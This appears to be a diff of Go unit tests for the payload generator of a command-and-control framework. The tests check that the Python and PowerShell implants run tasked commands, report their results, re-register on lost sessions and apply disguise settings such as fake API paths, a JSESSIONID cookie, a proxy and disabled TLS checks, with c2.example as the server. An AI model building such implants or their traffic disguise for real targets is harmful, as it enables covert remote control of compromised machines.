@@ -6,6 +6,8 @@ import (
 	"path/filepath"
 	"strings"
 	"testing"
+
+	"github.com/Autumn-27/artex/config"
 )
 
 func TestGeneratePythonPayloadCompiles(t *testing.T) {
@@ -51,6 +53,9 @@ func TestGeneratePowerShellPayloadParses(t *testing.T) {
 	}
 	pwsh, err := exec.LookPath("pwsh")
 	if err != nil {
+		pwsh, err = exec.LookPath("powershell")
+	}
+	if err != nil {
 		t.Skip("pwsh not available")
 	}
 	check := `$e=$null; [void][System.Management.Automation.Language.Parser]::ParseFile('` + strings.ReplaceAll(file, `'`, `''`) + `',[ref]$null,[ref]$e); if($e.Count){$e|%{$_.Message}; exit 1}`
@@ -59,16 +64,16 @@ func TestGeneratePowerShellPayloadParses(t *testing.T) {
 	}
 }
 
-// 回归：poll 响应是 {data: <sealed>}，脚本必须解密后再取 tasks；PowerShell
-// 变量名大小写不敏感，响应变量不能叫 $poll（会覆盖 $POLL 间隔）。
+// 回归：poll 响应是 {data: <sealed>}（或自定义 ENV_FIELD），脚本必须解密后再取 tasks；
+// PowerShell 变量名大小写不敏感，响应变量不能叫 $poll（会覆盖 $POLL 间隔）。
 func TestPayloadsDecryptPollResponse(t *testing.T) {
 	py, _ := GeneratePayload("linux", "python", PayloadParams{BaseURL: "https://x", PathToken: "p", PayloadToken: "t", Secret: "s"})
-	if !strings.Contains(py, `open_env(resp["data"])`) {
-		t.Fatal("python implant does not open the poll envelope")
+	if !strings.Contains(py, `open_env(resp[ENV_FIELD])`) || !strings.Contains(py, `ENV_FIELD = "data"`) {
+		t.Fatal("python implant does not open the poll envelope via ENV_FIELD")
 	}
 	ps, _ := GeneratePayload("windows", "powershell", PayloadParams{BaseURL: "https://x", PathToken: "p", PayloadToken: "t", Secret: "s"})
-	if !strings.Contains(ps, "OpenEnv $resp.data") || strings.Contains(ps, "$poll = Send") {
-		t.Fatal("powershell implant must decrypt poll data without shadowing $POLL")
+	if !strings.Contains(ps, "OpenEnv $resp.$ENV_FIELD") || !strings.Contains(ps, "$ENV_FIELD = 'data'") || strings.Contains(ps, "$poll = Send") {
+		t.Fatal("powershell implant must decrypt poll data via $ENV_FIELD without shadowing $POLL")
 	}
 }
 
@@ -120,5 +125,127 @@ func TestPayloadsReRegisterAfterSessionLost(t *testing.T) {
 	}
 	if !strings.Contains(ps, "function Establish") || !strings.Contains(ps, "$code -eq 401") {
 		t.Fatal("powershell implant must re-register on 401")
+	}
+}
+
+func TestPayloadsTelemetryTruthfulTruncationAndExitCode(t *testing.T) {
+	py, err := GeneratePayload("linux", "python", PayloadParams{
+		BaseURL: "https://x", PathToken: "p", PayloadToken: "t", Secret: "s", MaxOutputBytes: 4096,
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if !strings.Contains(py, "MAX_OUT = 4096") ||
+		!strings.Contains(py, "out, rc, trunc = run(t[\"command\"])") ||
+		!strings.Contains(py, `"truncated": trunc`) ||
+		strings.Contains(py, `"truncated": False}`) {
+		t.Fatal("python implant must report truthful truncated flag and respect MAX_OUT")
+	}
+
+	ps, err := GeneratePayload("windows", "powershell", PayloadParams{
+		BaseURL: "https://x", PathToken: "p", PayloadToken: "t", Secret: "s", MaxOutputBytes: 4096,
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, want := range []string{
+		"[int]$MAXOUT = 4096",
+		"$rc = if ($null -eq $LASTEXITCODE) { 0 } else { [int]$LASTEXITCODE }",
+		"$isTrunc = $raw.Length -gt $MAXOUT",
+		"$st = if ($rc -ne 0) { 'error' } else { 'done' }",
+		`$errMsg = if ($rc -ne 0) { "exit code $rc" } else { '' }`,
+		"truncated=$isTrunc",
+	} {
+		if !strings.Contains(ps, want) {
+			t.Fatalf("powershell implant missing %q", want)
+		}
+	}
+	if strings.Contains(ps, "status='done'; output=$out; error=''; truncated=$false") {
+		t.Fatal("powershell implant must not hardcode status='done' or truncated=$false")
+	}
+}
+
+func TestPyQuoteEscapesNulAndInvalidUTF8(t *testing.T) {
+	got := pyQuote("a\x001\n\"b\"\\\xff")
+	if !strings.Contains(got, `\x001`) {
+		t.Fatalf("expected NUL escaped as \\x00, got %s", got)
+	}
+	if !strings.Contains(got, `\n\"b\"\\`) {
+		t.Fatalf("expected standard escapes preserved, got %s", got)
+	}
+	if strings.Contains(got, "\xff") {
+		t.Fatalf("invalid UTF-8 byte should be replaced, got %s", got)
+	}
+}
+
+func TestPayloadsMalleableAndConfigDefaults(t *testing.T) {
+	prev := config.Snapshot().Config.C2
+	t.Cleanup(func() {
+		config.UpdateSnapshot(func(s *config.RuntimeSnapshot) {
+			s.Config.C2 = prev
+		})
+	})
+	config.UpdateSnapshot(func(s *config.RuntimeSnapshot) {
+		s.Config.C2.DefaultPollSeconds = 17
+		s.Config.C2.DefaultJitterPct = 25
+		s.Config.C2.MaxOutputBytes = 65536
+	})
+
+	p := PayloadParams{
+		BaseURL: "https://c2.example:8443", PathToken: "pt", PayloadToken: "tok", Secret: "sec",
+		ProxyURL:      "http://127.0.0.1:8080",
+		InsecureTLS:   true,
+		RegisterURI:   "/api/v1/init",
+		PollURI:       "/api/v1/sync",
+		ResultURI:     "/api/v1/ack",
+		Headers:       map[string]string{"X-Custom": "alpha"},
+		SignHeader:    "X-Sig",
+		SessionCookie: "JSESSIONID",
+		EnvelopeField: "blob",
+	}
+	py, err := GeneratePayload("linux", "python", p)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, want := range []string{
+		"POLL = 17",
+		"JITTER = 25",
+		"MAX_OUT = 65536",
+		`PROXY = "http://127.0.0.1:8080"`,
+		"INSECURE_TLS = True",
+		`REG_PATH = "/api/v1/init"`,
+		`POLL_PATH = "/api/v1/sync"`,
+		`RES_PATH = "/api/v1/ack"`,
+		`SIGN_HEADER = "X-Sig"`,
+		`SESSION_COOKIE = "JSESSIONID"`,
+		`ENV_FIELD = "blob"`,
+		`X-Custom`,
+	} {
+		if !strings.Contains(py, want) {
+			t.Fatalf("python payload missing %q", want)
+		}
+	}
+
+	ps, err := GeneratePayload("windows", "powershell", p)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, want := range []string{
+		"[int]$POLL = 17",
+		"[int]$JITTER = 25",
+		"[int]$MAXOUT = 65536",
+		`$PROXY = 'http://127.0.0.1:8080'`,
+		"$INSECURE_TLS = $true",
+		`$REG_PATH = '/api/v1/init'`,
+		`$POLL_PATH = '/api/v1/sync'`,
+		`$RES_PATH = '/api/v1/ack'`,
+		`$SIGN_HEADER = 'X-Sig'`,
+		`$SESSION_COOKIE = 'JSESSIONID'`,
+		`$ENV_FIELD = 'blob'`,
+		`'X-Custom'='alpha'`,
+	} {
+		if !strings.Contains(ps, want) {
+			t.Fatalf("powershell payload missing %q", want)
+		}
 	}
 }
